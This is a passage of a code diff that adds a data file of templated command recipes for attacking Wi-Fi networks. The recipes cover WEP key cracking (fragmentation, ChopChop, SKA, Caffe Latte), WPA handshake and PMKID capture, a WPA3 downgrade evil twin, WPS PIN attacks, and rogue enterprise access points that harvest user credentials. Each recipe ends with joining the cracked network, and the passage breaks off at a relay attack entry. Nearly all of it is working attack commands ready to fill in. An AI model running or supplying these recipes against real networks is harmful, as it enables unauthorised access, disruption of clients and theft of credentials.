+{title:&quot;Fake Authentication&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -1 0 -e \&quot;{essid}\&quot; -a {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Fragmentation Attack&quot;, note:&quot;say 'y' when asked&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -5 -b {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Forge ARP Packet&quot;, note:&quot;use the .xor file from step 7&quot;,cmds:[
+{c:&quot;packetforge-ng -0 -a {bssid} -h {mac} -k 255.255.255.255 -l 255.255.255.255 -y fragment.xor -w forged-arp&quot;},
+]},
+{title:&quot;Re-do Fake Auth (before inject)&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -1 0 -e \&quot;{essid}\&quot; -a {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Inject Forged Packet&quot;, note:&quot;say 'y' when asked&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -2 -r forged-arp {mon}&quot;},
+]},
+{title:&quot;Crack&quot;,cmds:[
+{c:&quot;sudo aircrack-ng {cap}-01.cap&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wep.conf&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wep.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WEP CHOPCHOP =====================
+{
+id:&quot;wep-chop&quot;, cat:&quot;wep&quot;, title:&quot;WEP No Clients (ChopChop)&quot;, desc:&quot;WEP OPN without clients. Fake auth + chopchop + forge ARP + inject.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Get Your MAC&quot;,cmds:[
+{c:&quot;macchanger --show {mon}&quot;},
+]},
+{title:&quot;Scan for Target&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Capture Packets&quot;, note:&quot;keep running&quot;,cmds:[
+{c:&quot;sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}&quot;},
+]},
+{title:&quot;Fake Authentication&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -1 0 -e \&quot;{essid}\&quot; -a {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;ChopChop Attack&quot;, note:&quot;say 'y', let it run&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -4 -b {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Forge ARP Packet&quot;, note:&quot;use the .xor file from step 7&quot;,cmds:[
+{c:&quot;packetforge-ng -0 -a {bssid} -h {mac} -k 255.255.255.255 -l 255.255.255.255 -y chopchop.xor -w forged-arp&quot;},
+]},
+{title:&quot;Re-do Fake Auth&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -1 0 -e \&quot;{essid}\&quot; -a {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Inject Forged Packet&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -2 -r forged-arp {mon}&quot;},
+]},
+{title:&quot;Crack&quot;,cmds:[
+{c:&quot;sudo aircrack-ng {cap}-01.cap&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wep.conf&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wep.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WEP SKA =====================
+{
+id:&quot;wep-ska&quot;, cat:&quot;wep&quot;, title:&quot;WEP SKA (Shared Key Auth)&quot;, desc:&quot;WEP with SKA. Deauth client to capture SKA keystream, then ARP replay.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Scan &amp; Identify SKA&quot;, note:&quot;AUTH column shows SKA&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Capture Packets&quot;, note:&quot;keep running&quot;,cmds:[
+{c:&quot;sudo airodump-ng -w {cap} --bssid {bssid} -c {channel} {mon}&quot;},
+]},
+{title:&quot;Deauth Client to Capture SKA Keystream&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}&quot;},
+]},
+{title:&quot;Fake Shared Key Auth&quot;, note:&quot;use captured .xor keystream&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -1 0 -e \&quot;{essid}\&quot; -a {bssid} -h {mac} -y {cap}-01-*.xor {mon}&quot;},
+]},
+{title:&quot;ARP Replay Attack&quot;,cmds:[
+{c:&quot;sudo aireplay-ng --arpreplay -b {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Deauth Again (trigger ARP)&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}&quot;},
+]},
+{title:&quot;Crack&quot;,cmds:[
+{c:&quot;sudo aircrack-ng {cap}-01.cap&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wep.conf&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wep.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WEP CAFFE LATTE / HIRTE (CLIENT-SIDE) =====================
+{
+id:&quot;wep-client&quot;, cat:&quot;wep&quot;, title:&quot;WEP Client-Side (Caffe Latte / Hirte)&quot;, desc:&quot;No AP present. Client probing for WEP network. Fake AP with airbase-ng captures &amp; replays client ARPs to generate IVs.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Find Probing Clients&quot;, note:&quot;look for WEP probe requests in bottom pane&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg {mon}&quot;},
+]},
+{title:&quot;Get Your MAC&quot;,cmds:[
+{c:&quot;macchanger --show {mon}&quot;},
+]},
+{title:&quot;Start Fake AP (Caffe Latte)&quot;, note:&quot;-L = Caffe Latte, -N = Hirte (try both)&quot;,cmds:[
+{c:&quot;sudo airbase-ng -a {bssid} --essid \&quot;{essid}\&quot; -W 1 -L -c {channel} {mon}&quot;,note:&quot;Caffe Latte (ARP bit-flip replay)&quot;},
+{c:&quot;sudo airbase-ng -a {bssid} --essid \&quot;{essid}\&quot; -W 1 -N -c {channel} {mon}&quot;,note:&quot;Hirte (fragmentation-based, try if Caffe Latte fails)&quot;},
+]},
+{title:&quot;Capture IVs on at0&quot;, note:&quot;new terminal, at0 is created by airbase-ng&quot;,cmds:[
+{c:&quot;sudo airodump-ng -c {channel} --bssid {bssid} -w {cap} at0&quot;},
+]},
+{title:&quot;Crack (wait for ~20k+ IVs in #Data)&quot;,cmds:[
+{c:&quot;sudo aircrack-ng {cap}-01.cap&quot;},
+]},
+{title:&quot;Stop airbase-ng &amp; Monitor&quot;,cmds:[
+{c:&quot;# CTRL+C the airbase-ng terminal&quot;},
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wep.conf&quot;, note:&quot;use hex key WITHOUT colons, lowercase&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    key_mgmt=NONE
+    wep_key0={pass}
+    wep_tx_keyidx=0
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wep.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WPA/WPA2 PSK =====================
+{
+id:&quot;wpa-psk&quot;, cat:&quot;wpa&quot;, title:&quot;WPA/WPA2 PSK (Deauth + Handshake)&quot;, desc:&quot;Capture 4-way handshake via deauthentication, crack with aircrack-ng.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Scan for Target&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Capture Handshake&quot;, note:&quot;keep running, wait for WPA handshake message&quot;,cmds:[
+{c:&quot;sudo airodump-ng --bssid {bssid} -c {channel} -w {cap} {mon}&quot;},
+]},
+{title:&quot;Deauth Client&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng -0 5 -a {bssid} -c {client} {mon}&quot;},
+{c:&quot;sudo aireplay-ng -0 5 -a {bssid} {mon}&quot;,note:&quot;broadcast all clients&quot;},
+]},
+{title:&quot;Crack Handshake&quot;,cmds:[
+{c:&quot;sudo aircrack-ng -w {wordlist} {cap}-01.cap&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wpa.conf&quot;, note:&quot;set proto to WPA or WPA2 as needed&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    psk=&quot;{pass}&quot;
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wpa.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WPA/WPA2 PMKID (CLIENTLESS) =====================
+{
+id:&quot;wpa-pmkid&quot;, cat:&quot;wpa&quot;, title:&quot;WPA/WPA2 PMKID (Clientless)&quot;, desc:&quot;Capture PMKID from AP's first EAPOL frame. No clients needed. Works if AP includes PMKID in RSN IE.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Scan for Target&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Capture PMKID with hcxdumptool&quot;, note:&quot;CTRL+C after ~60s or when FOUND PMKID appears&quot;,cmds:[
+{c:&quot;sudo hcxdumptool -i {mon} --filterlist_ap={bssid} --filtermode=2 --enable_status=1 -o pmkid.pcapng&quot;},
+{c:&quot;sudo hcxdumptool -i {mon} -c {channel} --filterlist_ap={bssid} --filtermode=2 --enable_status=1 -o pmkid.pcapng&quot;,note:&quot;pin to specific channel&quot;},
+]},
+{title:&quot;Convert to Hashcat Format&quot;,cmds:[
+{c:&quot;hcxpcapngtool pmkid.pcapng -o hash.22000&quot;},
+{c:&quot;cat hash.22000&quot;,note:&quot;verify output is not empty&quot;},
+]},
+{title:&quot;Crack with Hashcat&quot;,cmds:[
+{c:&quot;hashcat -a 0 -m 22000 hash.22000 {wordlist} --force&quot;},
+]},
+{title:&quot;Alternative: Crack with aircrack-ng&quot;, note:&quot;convert first&quot;,cmds:[
+{c:&quot;hcxpcapngtool --hccapx=pmkid.hccapx pmkid.pcapng&quot;,note:&quot;convert to hccapx&quot;},
+{c:&quot;aircrack-ng -w {wordlist} pmkid.hccapx&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wpa.conf&quot;, note:&quot;set proto to WPA or WPA2 as needed&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    psk=&quot;{pass}&quot;
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wpa.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WPA3 DOWNGRADE =====================
+{
+id:&quot;wpa3-down&quot;, cat:&quot;wpa3&quot;, title:&quot;WPA3 SAE Downgrade&quot;, desc:&quot;Create evil twin with WPA2 only, deauth clients from real AP, capture handshake when they connect to us.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor on 1st Interface (for recon)&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Scan for Target&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Stop Monitor (need managed for hostapd)&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write rogue.conf&quot;, note:&quot;use 2nd interface for the evil twin&quot;, conf:`interface={iface2}
+driver=nl80211
+hw_mode=g
+channel={channel}
+ssid={essid}
+mana_wpaout=hostapd.hccapx
+wpa=2
+wpa_key_mgmt=WPA-PSK
+wpa_pairwise=TKIP CCMP
+wpa_passphrase=12345678`},
+{title:&quot;Run Evil Twin&quot;, note:&quot;CTRL+C when you see AP-STA-POSSIBLE-PSK-MISMATCH&quot;,cmds:[
+{c:&quot;sudo hostapd-mana rogue.conf&quot;},
+]},
+{title:&quot;Deauth Clients from Real AP&quot;, note:&quot;new terminal, use monitor on 1st interface&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+{c:&quot;sudo iwconfig {mon} channel {channel}&quot;},
+{c:&quot;sudo aireplay-ng -0 0 -a {bssid} -c {client} {mon}&quot;},
+]},
+{title:&quot;Crack with Hashcat&quot;,cmds:[
+{c:&quot;hashcat -a 0 -m 2500 hostapd.hccapx {wordlist} --force&quot;},
+{c:&quot;# If 2500 fails, convert to 22000:&quot;},
+{c:&quot;hcxhash3cap --hccapx=hostapd.hccapx -c aux.pcap&quot;},
+{c:&quot;hcxpcapngtool aux.pcap -o hash.22000&quot;},
+{c:&quot;hashcat -a 0 -m 22000 hash.22000 {wordlist} --force&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wpa.conf (downgraded WPA2)&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    psk=&quot;{pass}&quot;
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:&quot;Write sae.conf (direct WPA3-SAE)&quot;, note:&quot;use if AP requires SAE connection&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    sae_password=&quot;{pass}&quot;
+    key_mgmt=SAE
+    ieee80211w=2
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wpa.conf&quot;},
+{c:&quot;# Or for WPA3-SAE direct:&quot;},
+{c:&quot;sudo wpa_supplicant -i {iface} -c sae.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WPS PIXIE DUST =====================
+{
+id:&quot;wps-pixie&quot;, cat:&quot;wps&quot;, title:&quot;WPS Pixie Dust (Offline)&quot;, desc:&quot;Fast offline WPS attack. Works if AP has weak PRNG.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Find WPS-Enabled APs&quot;, note:&quot;Lck must be No&quot;,cmds:[
+{c:&quot;wash -i {mon}&quot;},
+{c:&quot;wash -i {mon} -5&quot;,note:&quot;scan 5GHz too&quot;},
+]},
+{title:&quot;Fake Auth (keep running)&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng --fakeauth 30 -a {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Pixie Dust Attack&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;reaver -b {bssid} -i {mon} -v -K -c {channel}&quot;},
+{c:&quot;# Bully alternative (if reaver fails):&quot;},
+{c:&quot;bully -b {bssid} -c {channel} -d {mon}&quot;,note:&quot;-d enables Pixie Dust&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wpa.conf&quot;, note:&quot;reaver outputs the PSK&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    psk=&quot;{pass}&quot;
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wpa.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WPS ONLINE =====================
+{
+id:&quot;wps-online&quot;, cat:&quot;wps&quot;, title:&quot;WPS Online Brute Force&quot;, desc:&quot;Online PIN brute force. Slow but reliable if WPS is not locked.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Find WPS-Enabled APs&quot;,cmds:[
+{c:&quot;wash -i {mon}&quot;},
+]},
+{title:&quot;Check Known PINs (optional)&quot;,cmds:[
+{c:&quot;source /usr/share/airgeddon/known_pins.db&quot;},
+{c:&quot;echo ${{PINDB[\&quot;{bssid_prefix}\&quot;]}}&quot;,note:&quot;first 3 bytes without colons&quot;},
+]},
+{title:&quot;Fake Auth (keep running)&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo aireplay-ng --fakeauth 30 -a {bssid} -h {mac} {mon}&quot;},
+]},
+{title:&quot;Online Brute Force&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;reaver -i {mon} -b {bssid} -SNLAsvv -d 1 -r 5:3 -c {channel}&quot;},
+{c:&quot;# Bully alternative (if reaver fails):&quot;},
+{c:&quot;bully -b {bssid} -c {channel} -e {essid} {mon}&quot;},
+]},
+{title:&quot;NULL PIN Attack&quot;, note:&quot;try before brute force&quot;,cmds:[
+{c:&quot;reaver -i {mon} -b {bssid} -p '' -vvv -c {channel}&quot;,note:&quot;empty string PIN&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write wpa.conf&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    psk=&quot;{pass}&quot;
+    scan_ssid=1
+    key_mgmt=WPA-PSK
+    proto=WPA2
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c wpa.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WPA ENTERPRISE - EAPHAMMER =====================
+{
+id:&quot;ent-eaphammer&quot;, cat:&quot;ent&quot;, title:&quot;WPA Enterprise (eaphammer)&quot;, desc:&quot;Fake AP with eaphammer to capture EAP hashes, crack, connect.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor on Recon Interface&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Scan for MGT Network&quot;, note:&quot;AUTH column = MGT&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+]},
+{title:&quot;Capture to Extract Identity&quot;, note:&quot;look for EAP Identity in Wireshark&quot;,cmds:[
+{c:&quot;sudo airodump-ng {mon} -w {cap} -c {channel} --wps&quot;},
+{c:&quot;tshark -r {cap}-01.cap -Y '(eap &amp;&amp; wlan.ra == {bssid}) &amp;&amp; (eap.identity)' -T fields -e eap.identity&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Run eaphammer&quot;, note:&quot;uses 2nd interface in managed mode&quot;,cmds:[
+{c:&quot;cd /root/tools/eaphammer&quot;},
+{c:&quot;python3 ./eaphammer --cert-wizard&quot;,note:&quot;first time only&quot;},
+{c:&quot;python3 ./eaphammer -i {iface2} --auth wpa-eap --essid \&quot;{essid}\&quot; --creds --negotiate balanced&quot;},
+{c:&quot;# GTC downgrade (captures plaintext password, no cracking needed):&quot;},
+{c:&quot;python3 ./eaphammer -i {iface2} --auth wpa-eap --essid \&quot;{essid}\&quot; --creds --negotiate gtc-downgrade&quot;},
+{c:&quot;# Weakest negotiation (tries weakest EAP methods first):&quot;},
+{c:&quot;python3 ./eaphammer -i {iface2} --auth wpa-eap --essid \&quot;{essid}\&quot; --creds --negotiate weakest&quot;},
+]},
+{title:&quot;Deauth Clients&quot;, note:&quot;new terminal, use monitor on 1st interface&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+{c:&quot;sudo iwconfig {mon} channel {channel}&quot;},
+{c:&quot;sudo aireplay-ng -0 0 -a {bssid} -c {client} {mon}&quot;},
+]},
+{title:&quot;Crack Hash&quot;,cmds:[
+{c:&quot;cat ~/eaphammer/logs/hostapd-eaphammer.log | grep hashcat | awk '{{print $3}}' &gt; hashcat.5500&quot;},
+{c:&quot;hashcat -a 0 -m 5500 hashcat.5500 {wordlist} --force&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write enterprise.conf&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=PEAP
+    identity=&quot;{identity}&quot;
+    password=&quot;{pass}&quot;
+    phase1=&quot;peaplabel=0&quot;
+    phase2=&quot;auth=MSCHAPV2&quot;
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c enterprise.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== WPA ENTERPRISE - HOSTAPD-MANA =====================
+{
+id:&quot;ent-mana&quot;, cat:&quot;ent&quot;, title:&quot;WPA Enterprise (hostapd-mana manual)&quot;, desc:&quot;Manual fake AP with hostapd-mana, FreeRADIUS certs.&quot;,
+steps:[
+{title:&quot;Kill Processes&quot;,cmds:[
+{c:&quot;sudo airmon-ng check kill&quot;},
+]},
+{title:&quot;Start Monitor Mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+]},
+{title:&quot;Scan &amp; Capture&quot;,cmds:[
+{c:&quot;sudo airodump-ng --band abg --manufacturer --wps {mon}&quot;},
+{c:&quot;sudo airodump-ng {mon} -w {cap} -c {channel} --wps&quot;},
+]},
+{title:&quot;Extract Identity from Capture&quot;, note:&quot;need this for enterprise.conf later&quot;,cmds:[
+{c:&quot;tshark -r {cap}-01.cap -Y '(eap &amp;&amp; wlan.ra == {bssid}) &amp;&amp; (eap.identity)' -T fields -e eap.identity&quot;},
+{c:&quot;# If no identity in capture, deauth a client first (step below), then check again&quot;},
+{c:&quot;# Note the identity username - you'll need it for the connection conf&quot;},
+]},
+{title:&quot;Extract Certificate from Capture&quot;,cmds:[
+{c:&quot;tshark -r {cap}-01.cap -Y \&quot;wlan.bssid == {bssid} &amp;&amp; ssl.handshake.type == 11\&quot; -V&quot;},
+{c:&quot;# Export .der in Wireshark: EAP &gt; TLS &gt; Certificate &gt; Export Packet Bytes&quot;},
+{c:&quot;openssl x509 -inform der -in cert.der -text&quot;},
+]},
+{title:&quot;Prepare FreeRADIUS Certs&quot;, note:&quot;match target's cert fields from openssl output above&quot;,cmds:[
+{c:&quot;sudo apt install freeradius freeradius-utils&quot;,note:&quot;if not installed&quot;},
+{c:&quot;# Edit ca.cnf - match these fields from target cert:&quot;},
+{c:&quot;sudo nano /etc/freeradius/3.0/certs/ca.cnf&quot;},
+{c:&quot;# [certificate_authority] section: countryName, stateOrProvinceName,&quot;},
+{c:&quot;# localityName, organizationName, emailAddress, commonName&quot;},
+{c:&quot;# Edit server.cnf - same fields:&quot;},
+{c:&quot;sudo nano /etc/freeradius/3.0/certs/server.cnf&quot;},
+{c:&quot;# [server] section: countryName, stateOrProvinceName,&quot;},
+{c:&quot;# localityName, organizationName, emailAddress, commonName&quot;},
+{c:&quot;# Also set: private_key_password = whatever&quot;},
+{c:&quot;# Regenerate certs:&quot;},
+{c:&quot;cd /etc/freeradius/3.0/certs/ &amp;&amp; sudo rm -f dh &amp;&amp; sudo make&quot;},
+]},
+{title:&quot;Create mana.eap_user&quot;, note:&quot;save to /etc/hostapd-mana/mana.eap_user&quot;, conf:`* PEAP,TTLS,TLS,FAST
+&quot;t&quot; TTLS-PAP,TTLS-CHAP,TTLS-MSCHAP,MSCHAPV2,MD5,GTC,TTLS,TTLS-MSCHAPV2 &quot;pass&quot; [2]`},
+{title:&quot;Write mana.conf&quot;, note:&quot;hw_mode=g for 2.4GHz (ch 1-14), hw_mode=a for 5GHz (ch 36+)&quot;, conf:`ssid={essid}
+interface={iface2}
+driver=nl80211
+channel={channel}
+hw_mode=g
+ieee8021x=1
+eap_server=1
+eapol_key_index_workaround=0
+eap_user_file=/etc/hostapd-mana/mana.eap_user
+ca_cert=/etc/freeradius/3.0/certs/ca.pem
+server_cert=/etc/freeradius/3.0/certs/server.pem
+private_key=/etc/freeradius/3.0/certs/server.key
+private_key_passwd=whatever
+dh_file=/etc/freeradius/3.0/certs/dh
+auth_algs=1
+wpa=3
+wpa_key_mgmt=WPA-EAP
+wpa_pairwise=CCMP TKIP
+mana_wpe=1
+mana_credout=/tmp/hostapd.credout
+mana_eapsuccess=1
+mana_eaptls=1`},
+{title:&quot;Stop Monitor on 2nd Interface&quot;, note:&quot;hostapd needs managed mode&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Run hostapd-mana&quot;,cmds:[
+{c:&quot;sudo hostapd-mana mana.conf&quot;},
+]},
+{title:&quot;Deauth Clients&quot;, note:&quot;new terminal, monitor on 1st interface&quot;,cmds:[
+{c:&quot;sudo airmon-ng start {iface}&quot;},
+{c:&quot;sudo iwconfig {mon} channel {channel}&quot;},
+{c:&quot;sudo aireplay-ng -0 0 -a {bssid} -c {client} {mon}&quot;},
+]},
+{title:&quot;Crack (use asleap command from hostapd-mana output)&quot;,cmds:[
+{c:&quot;asleap -C &lt;challenge&gt; -R &lt;response&gt; -W {wordlist}&quot;},
+{c:&quot;# Or use hashcat:&quot;},
+{c:&quot;hashcat -a 0 -m 5500 /tmp/hostapd.credout {wordlist} --force&quot;},
+]},
+{title:&quot;Stop Monitor&quot;,cmds:[
+{c:&quot;sudo airmon-ng stop {mon}&quot;},
+]},
+{title:&quot;Write enterprise.conf&quot;, conf:`network={
+    ssid=&quot;{essid}&quot;
+    scan_ssid=1
+    key_mgmt=WPA-EAP
+    eap=PEAP
+    identity=&quot;{identity}&quot;
+    password=&quot;{pass}&quot;
+    phase1=&quot;peaplabel=0&quot;
+    phase2=&quot;auth=MSCHAPV2&quot;
+}`},
+{title:&quot;Connect&quot;,cmds:[
+{c:&quot;sudo wpa_supplicant -i {iface} -c enterprise.conf&quot;},
+]},
+{title:&quot;Get IP&quot;, note:&quot;new terminal&quot;,cmds:[
+{c:&quot;sudo dhclient {iface} -v&quot;},
+]},
+]},
+
+// ===================== ENTERPRISE RELAY =====================
+{
+id:&quot;ent-relay&quot;, cat:&quot;ent&quot;, title:&quot;WPA Enterprise Relay (sycophant)&quot;, desc:&quot;Relay MSCHAPv2 challenge/response to connect without cracking. Needs 3 interfaces.&quot;,
+steps:[
